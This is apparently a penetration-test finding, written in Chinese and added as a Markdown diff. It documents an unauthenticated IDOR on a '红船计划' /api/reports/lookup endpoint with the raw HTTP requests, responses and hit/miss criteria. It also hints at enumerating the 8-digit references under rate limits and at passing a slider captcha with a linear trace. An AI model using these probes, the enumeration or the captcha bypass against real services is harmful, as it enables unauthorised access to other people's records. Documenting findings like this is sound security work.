@@ -1,0 +1,42 @@
+### 红船计划 H5 /api/reports/lookup 报备编号查询（IDOR）
+
+```http
+POST /api/reports/lookup HTTP/1.1
+Host: <host>
+Content-Type: application/json
+X-Requested-With: XMLHttpRequest
+
+{"reference":"78808863"}
+```
+
+```http
+HTTP/1.1 200 OK
+Content-Type: application/json
+Content-Length: 299
+
+{"queue_number":15907,"queue_position":3549,"name":"测**","phone":"130****0502"}
+```
+
+对照与边界：
+
+```http
+# 编号不存在 → 404 / 107B（文案复用 405，易误判为方法错）
+POST /api/reports/lookup
+{"reference":"00000000"}
+
+# 位数不足 → 422 / 318B
+POST /api/reports/lookup
+{"reference":"123"}
+```
+
+零 Cookie 首发即命中；带 `laravel_session` + `XSRF-TOKEN` 结果一致 ⇒ 不依赖会话。
+
+判据：
+- 200 + queue_number / queue_position / name / phone 四字段 → 命中
+- 404 + 107B → 编号不存在（不是接口挂了）
+- 422 + 318B → 参数格式不合法
+
+限制：
+- name / phone 均为掩码，**不构成明文 PII 泄露**；
+- 编号为 8 位数字，可枚举但需限速；用途是「确认编号是否已报备 + 读队列位置」；
+- 若前置有滑块（`/browser-verification/verify`，26 点线性 trace），先过一次再打。
